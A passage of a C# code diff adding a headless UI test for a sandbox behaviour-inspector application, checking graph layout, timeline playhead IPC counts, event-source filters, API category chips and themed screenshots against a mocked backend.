+                crowdNodes.Add(new BehaviorGraphNode { Id = $"crowd-{c}", Kind = BehaviorGraphNodeKind.File, Label = $"f_{c}.tmp" });
+            }
+
+            graphCanvas.Graph = new BehaviorGraphModel { Nodes = crowdNodes, Edges = extendedEdges };
+            PumpUi(window);
+            Assert.False(graphCanvas.IsAmbientFloatRunning, "Ambient float must auto-pause above 60 nodes.");
+
+            // Restore normal model for Light + Dark G2 Graph screenshots!
+            graphCanvas.Graph = viewModel.Inspector.GraphModel;
+            graphCanvas.ResetLayout();
+            PumpUi(window);
+            CaptureIfRequested(window, screenshotDir, "redesign-graph-light.png");
+
+            viewModel.Settings.SetThemeDarkCommand.Execute(null);
+            await viewModel.Settings.WaitForPendingSaveAsync();
+            PumpUi(window);
+            CaptureIfRequested(window, screenshotDir, "redesign-graph-dark.png");
+
+            viewModel.Settings.SetThemeLightCommand.Execute(null);
+            await viewModel.Settings.WaitForPendingSaveAsync();
+            PumpUi(window);
+
+            // 4. T2 Dual-Layer Video-Editor Timeline: zero Coverage Gap badge, Playhead 0-IPC drag + 1-IPC seek on release,
+            //    blank-strip reset, LIFO Esc reset, and inline error banner + Retry recovery!
+            viewModel.Inspector.SelectTabTimelineCommand.Execute(null);
+            PumpUi(window);
+            InspectorTimelineView timelineView = FindSingleDescendant<InspectorTimelineView>(inspectorView);
+            Assert.DoesNotContain(
+                timelineView.GetVisualDescendants().OfType<TextBlock>().Where(tb => tb.IsEffectivelyVisible),
+                tb => (tb.Text ?? string.Empty).Contains("采集缺口", StringComparison.Ordinal));
+
+            TimelinePlayheadOverlay overlay = Assert.Single(timelineView.GetVisualDescendants().OfType<TimelinePlayheadOverlay>());
+            Assert.False(overlay.IsHitTestVisible);
+
+            // Playhead scrubbing preview MUST issue ZERO IPCs; dragging past newest on Page 1 stays 0 IPC,
+            // while releasing earlier than Page 1's oldest event on a 2-page DESC session issues 1 SeekTimestampUtc IPC!
+            int tlReqBeforeScrub = backend.SentRequests.Count(r => r.Command == IpcCommands.QuerySandboxTimeline);
+            viewModel.Inspector.UpdateTimelinePlayheadPreview(12.4);
+            viewModel.Inspector.UpdateTimelinePlayheadPreview(18.6);
+            PumpUi(window);
+            Assert.Equal("00:18.6", viewModel.Inspector.TimelinePlayheadText);
+            Assert.Equal(tlReqBeforeScrub, backend.SentRequests.Count(r => r.Command == IpcCommands.QuerySandboxTimeline));
+
+            await viewModel.Inspector.CommitTimelinePlayheadAsync(35.0);
+            PumpUi(window);
+            Assert.Equal(tlReqBeforeScrub, backend.SentRequests.Count(r => r.Command == IpcCommands.QuerySandboxTimeline));
+
+            await viewModel.Inspector.CommitTimelinePlayheadAsync(1.5);
+            PumpUi(window);
+            Assert.Equal(tlReqBeforeScrub + 1, backend.SentRequests.Count(r => r.Command == IpcCommands.QuerySandboxTimeline));
+            IpcRequest seekReq = backend.SentRequests.Last(r => r.Command == IpcCommands.QuerySandboxTimeline);
+            Assert.NotNull(seekReq.SandboxTimeline?.SeekTimestampUtc);
+
+            // Zoom viewport -> IsTimelineZoomed true -> place Playhead inside zoomed window to verify red needle across both tracks!
+            viewModel.Inspector.CommitTimelineViewport(4.0, 20.0);
+            viewModel.Inspector.UpdateTimelinePlayheadPreview(11.5);
+            PumpUi(window);
+            Assert.True(viewModel.Inspector.IsTimelineZoomed);
+            Assert.True(viewModel.Inspector.IsTimelineScoped);
+
+            CaptureIfRequested(window, screenshotDir, "redesign-timeline-light.png");
+
+            viewModel.Settings.SetThemeDarkCommand.Execute(null);
+            await viewModel.Settings.WaitForPendingSaveAsync();
+            PumpUi(window);
+            CaptureIfRequested(window, screenshotDir, "redesign-timeline-dark.png");
+
+            viewModel.Settings.SetThemeLightCommand.Execute(null);
+            await viewModel.Settings.WaitForPendingSaveAsync();
+            PumpUi(window);
+
+            // LIFO Esc: open a Timeline detail drawer -> 1st Esc closes drawer ONLY (keeps zoom!); 2nd Esc resets Timeline to Overview!
+            viewModel.Inspector.SelectedTimelineEventRow = viewModel.Inspector.TimelineEvents[0];
+            PumpUi(window);
+            Assert.True(viewModel.Inspector.HasDetailDrawer);
+            window.KeyPressQwerty(PhysicalKey.Escape, RawInputModifiers.None);
+            PumpUi(window);
+            Assert.False(viewModel.Inspector.HasDetailDrawer);
+            Assert.True(viewModel.Inspector.IsTimelineZoomed);
+
+            window.KeyPressQwerty(PhysicalKey.Escape, RawInputModifiers.None);
+            PumpUi(window);
+            Assert.False(viewModel.Inspector.IsTimelineZoomed);
+
+            // Explicit blank reset strip click returns zoomed timeline to full overview!
+            viewModel.Inspector.CommitTimelineViewport(5.0, 15.0);
+            PumpUi(window);
+            Assert.True(viewModel.Inspector.IsTimelineZoomed);
+            Border blankStrip = timelineView.FindControl<Border>("TimelineBlankResetStrip")!;
+            Point? stripOrigin = blankStrip.TranslatePoint(new Point(blankStrip.Bounds.Width * 0.5, blankStrip.Bounds.Height * 0.5), window);
+            Assert.NotNull(stripOrigin);
+            window.MouseDown(stripOrigin.Value, MouseButton.Left, RawInputModifiers.None);
+            window.MouseUp(stripOrigin.Value, MouseButton.Left, RawInputModifiers.None);
+            PumpUi(window);
+            Assert.False(viewModel.Inspector.IsTimelineZoomed);
+
+            // Simulated historical timeline backend failure displays inline error banner WITHOUT falsely disconnecting service!
+            bool failNextTimeline = true;
+            backend.CustomHandler = (req, _) =>
+            {
+                if (req.Command == IpcCommands.QuerySandboxTimeline && failNextTimeline)
+                {
+                    failNextTimeline = false;
+                    return Task.FromResult<IpcResponse?>(new IpcResponse(req.RequestId, Success: false, ErrorMessage: "Historical trace index unreadable"));
+                }
+
+                return Task.FromResult<IpcResponse?>(null);
+            };
+            await viewModel.Inspector.RetryLoadTimelineCommand.ExecuteAsync(null);
+            PumpUi(window);
+            Assert.True(viewModel.Inspector.HasTimelineError);
+            Assert.True(backend.IsServiceConnected);
+            Assert.True(timelineView.FindControl<Border>("TimelineErrorBanner")!.IsVisible);
+
+            await viewModel.Inspector.RetryLoadTimelineCommand.ExecuteAsync(null);
+            PumpUi(window);
+            Assert.False(viewModel.Inspector.HasTimelineError);
+            backend.CustomHandler = null;
+
+            // 5. E1 Unified ETW + API Events: zero "融合" anywhere, 全部 / 仅 ETW / 仅 API inclusive filtering,
+            //    5 zero-overlap API chips (内存与注入), lazy drawer 原始记录 (2) load, shared Process Scope chip!
+            viewModel.Inspector.SelectTabFilesCommand.Execute(null);
+            await viewModel.Inspector.WaitForPendingPageQueryAsync();
+            PumpUi(window);
+
+            InspectorEventsView eventsView = FindSingleDescendant<InspectorEventsView>(inspectorView);
+            Assert.Equal(3, viewModel.Inspector.PagedFiles.Count);
+            Assert.Contains(viewModel.Inspector.PagedFiles, f => f.SourceBadgeText == "ETW + API" && f.IsDualSource);
+            Assert.Contains(viewModel.Inspector.PagedFiles, f => f.SourceBadgeText == "ETW");
+            Assert.Contains(viewModel.Inspector.PagedFiles, f => f.SourceBadgeText == "API");
+
+            // Zero "融合" anywhere in visible Events UI!
+            Assert.DoesNotContain(
+                inspectorView.GetVisualDescendants().OfType<TextBlock>().Where(tb => tb.IsEffectivelyVisible),
+                tb => (tb.Text ?? string.Empty).Contains("融合", StringComparison.Ordinal));
+
+            // Source filter: 仅 ETW (2 rows: ETW+API + ETW), 仅 API (2 rows: ETW+API + API), 全部 (3 rows)!
+            viewModel.Inspector.SelectedEventsSourceFilter = viewModel.Inspector.EventsSourceFilterOptions[1]; // etw
+            await viewModel.Inspector.WaitForPendingPageQueryAsync();
+            Assert.Equal(2, viewModel.Inspector.PagedFiles.Count);
+
+            viewModel.Inspector.SelectedEventsSourceFilter = viewModel.Inspector.EventsSourceFilterOptions[2]; // api
+            await viewModel.Inspector.WaitForPendingPageQueryAsync();
+            Assert.Equal(2, viewModel.Inspector.PagedFiles.Count);
+
+            viewModel.Inspector.SelectedEventsSourceFilter = viewModel.Inspector.EventsSourceFilterOptions[0]; // all
+            await viewModel.Inspector.WaitForPendingPageQueryAsync();
+            Assert.Equal(3, viewModel.Inspector.PagedFiles.Count);
+
+            // Click dual-source ETW + API row -> Drawer shows 概览 | 原始记录 (2) -> clicking 原始记录 (2) lazy-loads BOTH raw records!
+            InspectorFileRow dualFile = Assert.Single(viewModel.Inspector.PagedFiles, f => f.IsDualSource);
+            int evidenceCallsBefore = backend.SentRequests.Count(r => r.Command == IpcCommands.GetUnifiedBehaviorEvidence);
+            viewModel.Inspector.SelectFileRowCommand.Execute(dualFile);
+            PumpUi(window);
+
+            Assert.True(viewModel.Inspector.HasDetailDrawer);
+            Assert.True(viewModel.Inspector.ShowDrawerTabs);
+            Assert.Equal(evidenceCallsBefore, backend.SentRequests.Count(r => r.Command == IpcCommands.GetUnifiedBehaviorEvidence));
+
+            await viewModel.Inspector.SelectDrawerRawRecordsTabCommand.ExecuteAsync(null);
+            PumpUi(window);
+            Assert.Equal(evidenceCallsBefore + 1, backend.SentRequests.Count(r => r.Command == IpcCommands.GetUnifiedBehaviorEvidence));
+            Assert.Equal(2, viewModel.Inspector.DrawerEvidenceItems.Count);
+            Assert.Contains(viewModel.Inspector.DrawerEvidenceItems, e => e.SourceKind == "ETW");
+            Assert.Contains(viewModel.Inspector.DrawerEvidenceItems, e => e.SourceKind == "API");
+
+            CaptureIfRequested(window, screenshotDir, "redesign-events-files-drawer-light.png");
+
+            viewModel.Settings.SetThemeDarkCommand.Execute(null);
+            await viewModel.Settings.WaitForPendingSaveAsync();
+            PumpUi(window);
+            CaptureIfRequested(window, screenshotDir, "redesign-events-files-drawer-dark.png");
+
+            viewModel.Settings.SetThemeLightCommand.Execute(null);
+            await viewModel.Settings.WaitForPendingSaveAsync();
+            PumpUi(window);
+
+            // Verify API sub-tab has strictly 5 clean zero-overlap chips: 全部 | 内存与注入 | 加密 | 脚本 | 系统!
+            viewModel.Inspector.CloseDetailDrawerCommand.Execute(null);
+            viewModel.Inspector.SelectTabApiCommand.Execute(null);
+            await viewModel.Inspector.WaitForPendingPageQueryAsync();
+            PumpUi(window);
+            Assert.Equal(5, viewModel.Inspector.ApiCategoryChips.Count);
+            Assert.Equal(
+                ["全部", "内存与注入", "加密", "脚本", "系统"],
+                viewModel.Inspector.ApiCategoryChips.Select(c => c.Label).ToList());
+            Assert.False(eventsView.FindControl<ComboBox>("FilesSourceFilterCombo")!.IsEffectivelyVisible);
+
+            // Compact 820x560 layout screenshot check for Live Analysis & Events!
+            window.Width = 820;
+            window.Height = 560;
+            viewModel.Inspector.SelectTabAnalysisCommand.Execute(null);
+            PumpUi(window);
+            CaptureIfRequested(window, screenshotDir, "redesign-analysis-compact-820.png", minWidth: 800, minHeight: 540);
+
+            viewModel.Inspector.SelectTabEventsCommand.Execute(null);
+            viewModel.Inspector.SelectEventsSubFilesCommand.Execute(null);
+            await viewModel.Inspector.WaitForPendingPageQueryAsync();
+            PumpUi(window);
+            CaptureIfRequested(window, screenshotDir, "redesign-events-compact-820.png", minWidth: 800, minHeight: 540);
+        }
+        finally
+        {
+            window.AllowExit = true;
+            window.Close();
+        }
+    }
+
+    private static void AssertZeroGraphOverlaps(BehaviorGraphCanvas canvas, IReadOnlyList<BehaviorGraphNode> nodes)
+    {
+        for (int i = 0; i < nodes.Count; i++)
+        {
+            Rect a = canvas.GetNodeBoundingBox(nodes[i]);
+            for (int j = i + 1; j < nodes.Count; j++)
+            {
+                Rect b = canvas.GetNodeBoundingBox(nodes[j]);
+                Assert.False(
+                    a.Intersects(b),
+                    $"Graph nodes '{nodes[i].Id}' ({a}) and '{nodes[j].Id}' ({b}) overlap!");
+            }
         }
     }
 }
